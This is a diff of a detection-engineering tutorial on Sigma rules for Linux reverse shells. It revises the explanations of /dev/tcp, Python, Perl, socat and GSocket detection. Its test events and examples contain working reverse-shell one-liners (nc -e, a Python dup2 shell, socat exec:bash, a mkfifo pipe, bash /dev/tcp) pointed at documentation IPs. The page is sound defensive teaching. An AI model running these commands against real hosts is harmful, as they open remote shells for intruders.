@@ -72,7 +72,7 @@ Four of the attacker's six commands get through. Before reading on, try to rewri
 ## The fixed process rule
 
 > [!SUCCESS]- Show the answer
-> Every `/dev/tcp` shell needs the path plus a redirection that ties the socket to the shell's input, which is `0>&1`, a `<&` read, or `exec` with a file descriptor. The Docker health check has the path but none of those. It stays quiet. The Python payloads all import `socket` and call `connect`, then hand the socket to a shell through `pty`, `dup2` or `subprocess`. The fixed rule requires the first two and any one of the last three. socat only becomes a shell when it runs `exec:` or `system:`.
+> Every `/dev/tcp` shell needs the path plus a redirection that ties the socket to the shell's input, which is `0>&1`, a `<&` read, or `exec` with a file descriptor. The Docker health check has the path but none of those. It stays quiet. A health check that opens `exec 3<>/dev/tcp/` to send an HTTP request does match, so filter it by its full command line. The Python payloads all import `socket` and call `connect`, then hand the socket to a shell through `pty`, `dup2` or `subprocess`. The fixed rule requires the first two and any one of the last three. socat only becomes a shell when it runs `exec:` or `system:`.
 
 ```sigma live focus="7-57"
 title: Reverse shell command line
@@ -145,7 +145,7 @@ level: high
   {"_expect": true, "_note": "Traditional netcat with -e", "Image": "/usr/bin/nc", "ParentImage": "/usr/bin/sh", "User": "www-data", "CommandLine": "nc -e /bin/sh 203.0.113.10 443"},
   {"_expect": true, "_note": "Python with os.dup2 and subprocess instead of pty.spawn", "Image": "/usr/bin/python3", "ParentImage": "/usr/bin/sh", "User": "www-data", "CommandLine": "python3 -c import socket,subprocess,os;s=socket.socket();s.connect(('203.0.113.10',443));[os.dup2(s.fileno(),f) for f in (0,1,2)];subprocess.call(['/bin/sh','-i'])"},
   {"_expect": true, "_note": "socat with a pty, the attacker's favourite for a full terminal", "Image": "/usr/bin/socat", "ParentImage": "/usr/bin/sh", "User": "www-data", "CommandLine": "socat exec:bash -li,pty,stderr,setsid,sigint,sane tcp:203.0.113.10:443"},
-  {"_expect": true, "_note": "A Perl one-liner connects out and execs an interactive shell", "Image": "/bin/sh", "ParentImage": "/usr/bin/perl", "User": "www-data", "CommandLine": "/bin/sh -i"},
+  {"_expect": true, "_note": "A Perl script forks and starts an interactive shell on its socket", "Image": "/bin/sh", "ParentImage": "/usr/bin/perl", "User": "www-data", "CommandLine": "/bin/sh -i"},
   {"_expect": true, "_note": "socat runs bash -i, seen from the child's side", "Image": "/usr/bin/bash", "ParentImage": "/usr/bin/socat", "User": "www-data", "CommandLine": "bash -i"},
   {"_expect": false, "_note": "An administrator starts an interactive shell over SSH", "Image": "/usr/bin/bash", "ParentImage": "/usr/sbin/sshd", "User": "alice", "CommandLine": "bash -i"},
   {"_expect": false, "_note": "A Docker health check tests the database port with /dev/tcp", "Image": "/usr/bin/bash", "ParentImage": "/usr/bin/containerd-shim-runc-v2", "User": "root", "CommandLine": "bash -c </dev/tcp/db.contoso.com/5432"},
@@ -154,7 +154,7 @@ level: high
 ]
 ```
 
-The last group looks at the shell from the other end. Perl, PHP and Python payloads open the socket in the interpreter and then start `sh -i` or `bash -i` with the socket as its input. The attacker can obfuscate the payload text any way they like. The child is still an interactive shell whose parent is an interpreter or a network tool. A web server's PHP process has no reason to start an interactive shell, and neither has `socat` outside a few admin scripts.
+The last group looks at the shell from the other end. PHP and Python payloads open the socket in the interpreter and then start `sh -i` or `bash -i` with the socket as its input. The attacker can obfuscate the payload text any way they like. The child is still an interactive shell whose parent is an interpreter or a network tool. A Perl one-liner that ends in `exec` escapes this group unless it forks first, because the shell replaces the Perl process and keeps Perl's parent. A web server's PHP process has no reason to start an interactive shell, and neither has `socat` outside a few admin scripts.
 
 The OpenBSD netcat that Ubuntu ships has no `-e`, so attackers on Ubuntu pipe a named pipe through it instead, as in `mkfifo /tmp/f; nc 203.0.113.10 443 < /tmp/f | sh > /tmp/f`. Neither rule on this page sees that one, because `nc` holds the socket and has no suspicious flag. Pair them with SigmaHQ's [Named Pipe Created Via Mkfifo](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_mkfifo_named_pipe_creation.yml).
 
@@ -163,7 +163,7 @@ The OpenBSD netcat that Ubuntu ships has no `-e`, so attackers on Ubuntu pipe a 
 
 ## Shells that open sockets
 
-SigmaHQ's [Linux Reverse Shell Indicator](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/network_connection/net_connection_lnx_back_connect_shell_dev.yml) takes the other approach and alerts when bash opens any connection that isn't to localhost. It needs no knowledge of the payload, so typed redirections, encoded payloads and future variants all match. The rule below adds `ksh`, which supports `/dev/tcp` as well, and `zsh`, whose `ztcp` module opens sockets. `dash`, the `/bin/sh` on Debian and Ubuntu, has no `/dev/tcp`. It can stay out.
+SigmaHQ's [Linux Reverse Shell Indicator](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/network_connection/net_connection_lnx_back_connect_shell_dev.yml) takes the other approach and alerts when bash opens any connection that isn't to localhost. It needs no knowledge of the payload, so typed redirections, encoded payloads and future variants all match. The rule below adds `ksh`, since ksh93 supports `/dev/tcp` as well, and `zsh`, whose `ztcp` module opens sockets. `dash`, the `/bin/sh` on Debian and Ubuntu, has no `/dev/tcp`. It can stay out.
 
 ```sigma live focus="7-15"
 title: Shell opened a network connection
@@ -208,7 +208,7 @@ filter:
   condition: not selection
 ```
 
-The filter names one destination and one port, so an attacker who gets into the same container and calls home still alerts. You shouldn't filter the health checks by command line here. A network event carries no command line in Sysmon for Linux, and matching on the process name alone would hide every reverse shell on the host.
+The filter names one destination and one port, so an attacker who gets into the same container and calls home still alerts. A command-line filter can't work here, because a network event carries no command line in Sysmon for Linux. Filtering on the process name alone would hide every bash reverse shell on the host.
 
 ## Severity and tuning
 
@@ -218,7 +218,7 @@ Both rules belong at high, with the network rule paging from internet-facing hos
 
 The first thing most operators do with a raw shell is upgrade it to a TTY, so `su`, `sudo` and editors work. The usual commands are `python3 -c 'import pty; pty.spawn("/bin/sh")'` and `/usr/bin/script -qc /bin/bash /dev/null`, followed by `stty raw -echo` on their side. The upgrade starts a new process even when the payload was typed into an existing shell, which gives you a process event for the case the command-line rule misses. SigmaHQ's Python Spawning Pretty TTY rule catches the Python form, and Interactive Bash Suspicious Children catches it under `bash -i`.
 
-Relay tools take the attacker's address out of the picture. Microsoft's November 2026 write-up on GSocket describes web server intrusions where `gs-netcat` and the operator both connect outbound to the public Global Socket relay network. In Microsoft's words, there is "no threat actor-owned IP address or domain to block". The shell's parent is `gs-netcat`, which holds the relay connection, so expect the network rule above to stay quiet. Hunt for `gs-netcat` process names, staging under `/dev/shm/.gs-`, and connections to `gsocket.io`. Add `/gs-netcat` to `selection_interactive_parent` once you know the binary names on your hosts.
+Relay tools take the attacker's address out of the picture. Microsoft's November 2026 write-up on GSocket describes web server intrusions where `gs-netcat` and the operator both connect outbound to the public Global Socket relay network. In Microsoft's words, there is "no threat actor-owned IP address or domain to block". The shell's parent is `gs-netcat`, which holds the relay connection, so expect the network rule above to stay quiet. Hunt for `gs-netcat` process names (Microsoft also saw it run as `systemd-remount-d`), staging under `/dev/shm/.gs-`, and connections to `gsocket.io`. Add `/gs-netcat` to `selection_interactive_parent` once you know the binary names on your hosts.
 
 ## Prevention and testing
 
@@ -231,6 +231,10 @@ timeout 3 bash -c 'bash -i >& /dev/tcp/192.0.2.10/4444 0>&1'
 ```
 
 The process rule should alert on the `/dev/tcp/` command line. The network rule alerts too if your sensor records attempts as well as completed connections.
+
+## Recordings in Labs
+
+<LabsRecordings tests="T1059.006-4" />
 
 ## Sigma rules on GitHub
 
